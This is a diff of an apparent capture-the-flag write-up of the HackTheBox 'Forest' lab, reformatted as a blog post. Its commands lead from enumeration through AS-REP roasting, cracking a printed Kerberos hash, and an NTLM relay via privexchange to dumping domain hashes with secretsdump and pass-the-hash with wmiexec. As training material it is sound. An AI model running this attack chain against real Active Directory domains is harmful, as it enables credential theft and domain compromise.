@@ -1,15 +1,21 @@
-HackTheBox Forest Writeup
+---
+layout: single
+title: "HTB: Forest"
+tags: ["Hack The Box"]
+archive_note: "Original notes from an authorised training lab. Tool versions and challenge environments may have changed."
+---
+Forest gave me an opportunity to explore Active Directory account misconfigurations and NTLM relay in a lab environment.
 
-# Overview
-  
-  ![](/img/HTBForest/Forest.PNG)
-  
-  As a general overview this box provided me with an oppertunity to explore some common exploits using user account misconfiguration and NTLM Relay attacks whilst reinforcing my prior knowledge using tools like nmap and enum4linux. 
-  
+## Overview
+
+  ![](/assets/images/HTBForest/Forest.PNG)
+
+  The lab also reinforced my familiarity with Nmap and enum4linux.
+
 ## Information Gathering
 
   We start by running nmap to get an overview of the ports open on the system.
-  
+
   ```
   > nmap -sC -sV 10.10.10.161
   Starting Nmap 7.80 ( https://nmap.org ) at 2020-01-09 06:40 EST
@@ -68,18 +74,18 @@ HackTheBox Forest Writeup
   ```
 
   Looking at our initial scan we discover that this machine is running active directory.  This is obvious as there are many common active directory services running such as kerberos on port 88, RPC on port 135, Netbios session service on port 139 and LDAP on port 389.
-  
+
   For future reference, kerberos is an authorization technology used by Windows to authenticate users to provide better system security. The general idea of kerberos is that the user will request an authentication ticket (TGT) from the domain controller where the user credentials will be validated before an encrypted TGT is returned. The user stores the TGT and when the session expires, another will be requested.
   The TGT is then used to request access to a service by sending TGT along with the service principle name to the domain controller to again be verified. If valid the domain controller will send back a valid session key that can be presented to a service to gain access.
-  
+
   Continuing on with enumeration we can run Enum4linux. Enum4linux is a tool used for enumerating information from windows systems and can retrieve information such as password policies, user names, group memberships and domain information.
-  
+
   ```
   > enum4linux -a 10.10.10.161
   ```
-  
+
   The -a flag in this command means "all enumeration," This outputs a huge amount of text so I won't include the output here however looking through the results we are able to find a list of users on the system.
-  
+
   ```
   Administrator
   Guest
@@ -94,45 +100,45 @@ HackTheBox Forest Writeup
   gilberte
   J.Robinson
   ```
-  
+
 ## Getting User
-  
-  A list of users on the machine opens up a huge amount of possibilities for attacks that can be performed. From general reading a few days before attempting this box I had come across a blog post by harmj0y about AS-REP Roasting which you can view [here](https://www.harmj0y.net/blog/activedirectory/roasting-as-reps/re). This attack relies on the "Do not require Kerberos preauthentication" setting being enabled on a user account. 
-  
-  Referring back to the information about kerberos covered in the enumeration stage, this setting enables the attacker to request this TGT and no authentication is required. 
-  
-  To attempt to exploit this misconfiguration I started by looking for a tool within the impacket library. The impacket library is a collection of python classes for working with network protocols and contains a variety of categories including kerberos, windows secrets, MiTM Attacks, WMI and SMB. 
-  
-  As the misconfiguration is related to the granting of tickets we know that this is going to be a kerberos attack. Looking through [this](https://www.secureauth.com/labs/open-source-tools/impacket) list of the different python classes we can see the GetNPUsers.py file which will attempt to get TGTs for users that have the "Do not require kerberos preauthentication" property set. 
-  
+
+  A list of users on the machine opens up a huge amount of possibilities for attacks that can be performed. From general reading a few days before attempting this box I had come across a blog post by harmj0y about AS-REP Roasting which you can view [here](https://www.harmj0y.net/blog/activedirectory/roasting-as-reps/re). This attack relies on the "Do not require Kerberos preauthentication" setting being enabled on a user account.
+
+  Referring back to the information about kerberos covered in the enumeration stage, this setting enables the attacker to request this TGT and no authentication is required.
+
+  To attempt to exploit this misconfiguration I started by looking for a tool within the impacket library. The impacket library is a collection of python classes for working with network protocols and contains a variety of categories including kerberos, windows secrets, MiTM Attacks, WMI and SMB.
+
+  As the misconfiguration is related to the granting of tickets we know that this is going to be a kerberos attack. Looking through [this](https://www.secureauth.com/labs/open-source-tools/impacket) list of the different python classes we can see the GetNPUsers.py file which will attempt to get TGTs for users that have the "Do not require kerberos preauthentication" property set.
+
   ```
   > ./GetNPUsers.py FOREST.htb.local/<user> -no-pass -dc-ip 10.10.10.161
   ```
-  
-  I ran this command with each discovered username until I was finally given a hash for the user svc-alfresco. 
-  
+
+  I ran this command with each discovered username until I was finally given a hash for the user svc-alfresco.
+
   ```
   $krb5asrep$23$svc-alfresco@HTB:e8bd5e316737b7a573591b64af83792f$2aafb1de402e03dd15f163dc9ca176b168318cdfeb47a1bf367b606147b0c5521267d76f0ae3aca9e40a8ad70318150e4a670c13b713e75a3e8a000e66d93d10640cc7cad1372f1c4d6ef66e783197316bba7ab2deadfb689ace101fadb8d38ad5bf9c212ee1097bc80a95435be320b63937233c0e84ac66b8f200499c525833fc29de3c85c7e7733a347de036670dd3dd3acc1b61cdd96c97fe26be56c5d8819b4b78e12e260f0f17ab1630e5996e70e8d2a36b43c539fe9252e3f16f375091bae928a9acab44d929fcf78f6afaa81edb12de1b1dac436f92a5847525e233ae
   ```
-  
+
   I could then run john to crack this hash and get the password which was "s3rvice".
-  
+
   ```
   > john svc-alfrescoHash.txt
   ```
-  
-  The final step was to now use these credentials to gain a shell in the system. As we discovered earlier in the nmap scan, port 5985 is open which is the remote management service. A quick google search reveals evil-winrm which will allow you to get a shell using valid credentials. 
-  
+
+  The final step was to now use these credentials to gain a shell in the system. As we discovered earlier in the nmap scan, port 5985 is open which is the remote management service. A quick google search reveals evil-winrm which will allow you to get a shell using valid credentials.
+
   ```
   > ./evil-winrm.rb -i 10.10.10.161 -u 'htb\svc-alfresco' -p 's3rvice'  
   ```
-  
+
   You can now access user.txt in the Desktop folder of svc-alfresco.
-  
+
 ## Elevating Privileges Part 1
 
-  Now that I had a user account I started my enumeration by looking at local group permissions. 
-  
+  Now that I had a user account I started my enumeration by looking at local group permissions.
+
   ```
   > net groups
 
@@ -179,13 +185,13 @@ HackTheBox Forest Writeup
   *View-Only Organization Management
   The command completed with one or more errors.
   ```
-  
-  Starting with net groups we are given a list of groups which we can do further research into. 
-  
-  Whilst researching these I found a blog post about an NTLM Relay attack which required a user with the Exchange Windows Permissions group. Before we can do this however we need a user that is in that group. 
-  
-  Using the following command we can see that svc-alfresco isn't currently part of the Exchange windows group, so we need to try to find a way to add them to it. 
-  
+
+  Starting with net groups we are given a list of groups which we can do further research into.
+
+  Whilst researching these I found a blog post about an NTLM Relay attack which required a user with the Exchange Windows Permissions group. Before we can do this however we need a user that is in that group.
+
+  Using the following command we can see that svc-alfresco isn't currently part of the Exchange windows group, so we need to try to find a way to add them to it.
+
   ```
   > net user /domain svc-alfresco
   User name                    svc-alfresco
@@ -214,16 +220,16 @@ HackTheBox Forest Writeup
   Global Group memberships     *Domain Users         *Service Accounts
   The command completed successfully.
   ```
-  
+
   We can add svc-alfresco to the group using the following command.
-  
+
   ```
   > net group "Exchange Windows Permissions" svc-alfresco /ADD
   The command completed successfully.
   ```
-  
-  Going back to look at svc-alfresco's groups again we can see that it has been added. 
-  
+
+  Going back to look at svc-alfresco's groups again we can see that it has been added.
+
   ```
   > net user /domain svc-alfresco
   User name                    svc-alfresco
@@ -257,18 +263,18 @@ HackTheBox Forest Writeup
 ## Elevating Privileges Part 2
 
   Looking at [this](https://dirkjanm.io/abusing-exchange-one-api-call-away-from-domain-admin/) blog post we can see that we first need to run the ntlmrelayx.py script.
-  
+
   We can run this with
-  
+
   ```
   > ./ntlmrelayx.py -t ldap://10.10.10.161 --escalate-user svc-alfresco
   ```
-  
+
   -t is used to specify the target which is the ldap protocol of the machine at ip 10.10.10.161. Rather than create a new user to do this we use --escalate-user so that it will use the existing user.
-  
-  With this running we can then open the http server which is used to authenticate. 
+
+  With this running we can then open the http server which is used to authenticate.
   For this task we use privexchange.py.
-  
+
   ```
   > ./privexchange.py -ah 10.10.14.27 10.10.10.161 -u 'svc-alfresco' -d htb.local
   Password:
@@ -288,13 +294,13 @@ HackTheBox Forest Writeup
   File "/usr/lib/python2.7/socket.py", line 575, in create_connection raise err
   socket.error: [Errno 111] Connection refused
   ```
-  
+
   You don't need to worry about the errors shown the program is still going to work.
-  
-  We then navigate to http://localhost/privexchange and use svc-alfresco's credentials. 
-  
+
+  We then navigate to http://localhost/privexchange and use svc-alfresco's credentials.
+
   If you now look back to the terminal where you executed the ntlmrelayx command it should show an incomming connection.
-  
+
   ```
   [*] Protocol Client HTTP loaded..
   [*] Protocol Client HTTPS loaded..
@@ -324,9 +330,9 @@ HackTheBox Forest Writeup
   ```
 
 ## Getting Root
- 
- svc-alfresco now has elevated privileges and so going back to impacket we can use the secretsdump,py script to dump all users including the administrator hashes. 
- 
+
+ svc-alfresco now has elevated privileges and so going back to impacket we can use the secretsdump,py script to dump all users including the administrator hashes.
+
  ```
  > ./secretsdump.py htb.local/svcalfresco@10.10.10.161 -just-dc
   Impacket v0.9.20 - Copyright 2019 SecureAuth Corporation
@@ -368,23 +374,23 @@ HackTheBox Forest Writeup
   FOREST$:1000:aad3b435b51404eeaad3b435b51404ee:a19bb00ce4342a7fb668b0c2028ab9a9:::
   EXCH01$:1103:aad3b435b51404eeaad3b435b51404ee:050105bb043f5b8ffc3a9fa99b5ef7c1:::
   ```
-  
+
   We use the -just-dc flag so that the program only targets the domain controller.
-  
+
   Here at the top we have the administrators hash that we can attempt to crack.
-  
+
   ```
   htb.local\Administrator:500:aad3b435b51404eeaad3b435b51404ee:32693b11e6aa90eb43d32c72a07ceea6:::
   ```
-  
+
   Cracking this hash fails, so we need to use it another way.
-  
+
   From prior reading I had read that rather than cracking hashes you can relay them on to the system in place of the password. I found a tool to do this in impacket by the name of wmiexec.
-  
+
   Running wmiexec returned a CMD shell with full administrator privileges.
-  
+
   ```
   > ./wmiexec.py htb/administrator@10.10.10.161 -hashes 'aad3b435b51404eeaad3b435b51404ee:32693b11e6aa90eb43d32c72a07ceea6'
   ```
 
-  You can now access root.txt in the Desktop folder of administrator. 
+  You can now access root.txt in the Desktop folder of administrator.
